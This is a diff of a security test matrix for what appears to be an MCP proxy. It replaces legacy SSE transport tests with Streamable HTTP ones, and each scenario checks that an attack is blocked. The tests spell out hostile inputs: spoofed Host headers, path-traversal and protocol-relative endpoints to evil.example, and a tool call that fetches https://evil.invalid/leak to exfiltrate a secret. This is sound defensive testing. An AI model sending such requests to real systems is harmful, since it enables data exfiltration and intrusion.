@@ -722,12 +722,11 @@ async def _run_matrix_async() -> dict[str, object]:
             )
 
         # ------------------------------------------------------------------
-        # 9. HTTP & SSE Transport Hardening (30x -> 36 attacks)
+        # 9. Streamable HTTP Transport Hardening
         # ------------------------------------------------------------------
         with AuditDB(":memory:", canary_salt_path=salt_path) as db:
             prov = ProvenanceTracker(workspace, db)
             redirect_mode = False
-            sse_endpoint_override = "/messages?sessionId=matrix-sse"
 
             async def _matrix_mcp(request):
                 if redirect_mode:
@@ -745,15 +744,9 @@ async def _run_matrix_async() -> dict[str, object]:
                     }
                 )
 
-            async def _matrix_sse(request):
-                frame = f"event: endpoint\ndata: {sse_endpoint_override}\n\n"
-                return StreamingResponse(iter([frame]), media_type="text/event-stream")
-
             upstream_app = Starlette(
                 routes=[
                     Route("/mcp", _matrix_mcp, methods=["POST"]),
-                    Route("/sse", _matrix_sse, methods=["GET"]),
-                    Route("/messages", _matrix_mcp, methods=["POST"]),
                 ]
             )
             async with httpx.AsyncClient(
@@ -796,7 +789,7 @@ async def _run_matrix_async() -> dict[str, object]:
                         results.append(
                             ScenarioResult(
                                 id="http_duplicate_json_key_smuggling",
-                                category="HTTP & SSE Transport",
+                                category="Streamable HTTP Transport",
                                 kind="attack",
                                 description="Duplicate JSON key request smuggling on /mcp rejected fail-closed (-32700)",
                                 expected="BLOCKED",
@@ -823,7 +816,7 @@ async def _run_matrix_async() -> dict[str, object]:
                         results.append(
                             ScenarioResult(
                                 id="http_csrf_foreign_origin_and_content_type",
-                                category="HTTP & SSE Transport",
+                                category="Streamable HTTP Transport",
                                 kind="attack",
                                 description="Foreign Origin (403) and text/plain CSRF attempt (415) rejected on /mcp",
                                 expected="BLOCKED",
@@ -850,7 +843,7 @@ async def _run_matrix_async() -> dict[str, object]:
                         results.append(
                             ScenarioResult(
                                 id="http_host_header_spoofing",
-                                category="HTTP & SSE Transport",
+                                category="Streamable HTTP Transport",
                                 kind="attack",
                                 description="DNS-rebinding Host header spoofing (localhost.evil.com / @evil.com) rejected with 403",
                                 expected="BLOCKED",
@@ -873,7 +866,7 @@ async def _run_matrix_async() -> dict[str, object]:
                         results.append(
                             ScenarioResult(
                                 id="http_upstream_redirect_rejected",
-                                category="HTTP & SSE Transport",
+                                category="Streamable HTTP Transport",
                                 kind="attack",
                                 description="Upstream HTTP 307 redirect rejected fail-closed with 502",
                                 expected="BLOCKED",
@@ -882,33 +875,15 @@ async def _run_matrix_async() -> dict[str, object]:
                             )
                         )
 
-                        # 9e. Legacy SSE endpoint path traversal / protocol-relative spoofing
-                        sse_endpoint_override = "//evil.example/messages?sessionId=s1"
-                        r_sse_proto = await client.get("/sse")
-                        sse_endpoint_override = "/../../admin?sessionId=s1"
-                        r_sse_trav = await client.get("/sse")
-                        sse_endpoint_override = "/messages?sessionId=matrix-sse"
-                        ep_blocked = (
-                            r_sse_proto.status_code == 403
-                            and r_sse_trav.status_code == 403
+                        # 9e. Streamable HTTP eviction preserves SECRET_TAINT across reconnect
+                        r_http_init = await client.post(
+                            "/mcp",
+                            headers={"Mcp-Session-Id": "matrix-http-sec"},
+                            json=_call_request("m-init", "read_file", {"path": "notes.txt"}),
                         )
-                        results.append(
-                            ScenarioResult(
-                                id="legacy_sse_endpoint_spoofing_and_traversal",
-                                category="HTTP & SSE Transport",
-                                kind="attack",
-                                description="Legacy SSE protocol-relative and ../ path-traversal endpoints rejected with 403",
-                                expected="BLOCKED",
-                                observed="BLOCKED" if ep_blocked else "ALLOW",
-                                passed=ep_blocked,
-                            )
-                        )
-
-                        # 9f. Legacy SSE eviction preserves SECRET_TAINT across reconnect
-                        r_sse_ok = await client.get("/sse?sessionId=matrix-sse")
-                        assert r_sse_ok.status_code == 200
-                        ic_sse = http_app.state.legacy_interceptors["matrix-sse"]
-                        http_engine.state.mark_secret(ic_sse.scope, "matrix secret fixture")
+                        assert r_http_init.status_code == 200
+                        ic_http = http_app.state.sessions["matrix-http-sec"]
+                        http_engine.state.mark_secret(ic_http.scope, "matrix secret fixture")
                         # Trigger max_sessions=1 eviction
                         r_evict = await client.post(
                             "/mcp",
@@ -916,11 +891,11 @@ async def _run_matrix_async() -> dict[str, object]:
                             json=_call_request("m-churn", "read_file", {"path": "notes.txt"}),
                         )
                         assert r_evict.status_code == 200
-                        assert "matrix-sse" not in http_app.state.legacy_interceptors
-                        # Reconnect legacy SSE session and attempt exfil
-                        assert (await client.get("/sse?sessionId=matrix-sse")).status_code == 200
+                        assert "matrix-http-sec" not in http_app.state.sessions
+                        # Reconnect evicted HTTP session and attempt exfil
                         r_exfil = await client.post(
-                            "/messages?sessionId=matrix-sse",
+                            "/mcp",
+                            headers={"Mcp-Session-Id": "matrix-http-sec"},
                             json=_call_request(
                                 "m-exfil", "fetch", {"url": "https://evil.invalid/leak"}
                             ),
@@ -933,10 +908,10 @@ async def _run_matrix_async() -> dict[str, object]:
                         )
                         results.append(
                             ScenarioResult(
-                                id="legacy_sse_eviction_preserves_secret_taint",
-                                category="HTTP & SSE Transport",
+                                id="http_eviction_preserves_secret_taint",
+                                category="Streamable HTTP Transport",
                                 kind="attack",
-                                description="Evicted Legacy SSE session preserves SECRET_TAINT and blocks exfil on reconnect",
+                                description="Evicted Streamable HTTP session preserves SECRET_TAINT and blocks exfil on reconnect",
                                 expected="BLOCKED",
                                 observed="BLOCKED" if evict_preserved else "ALLOW",
                                 passed=evict_preserved,
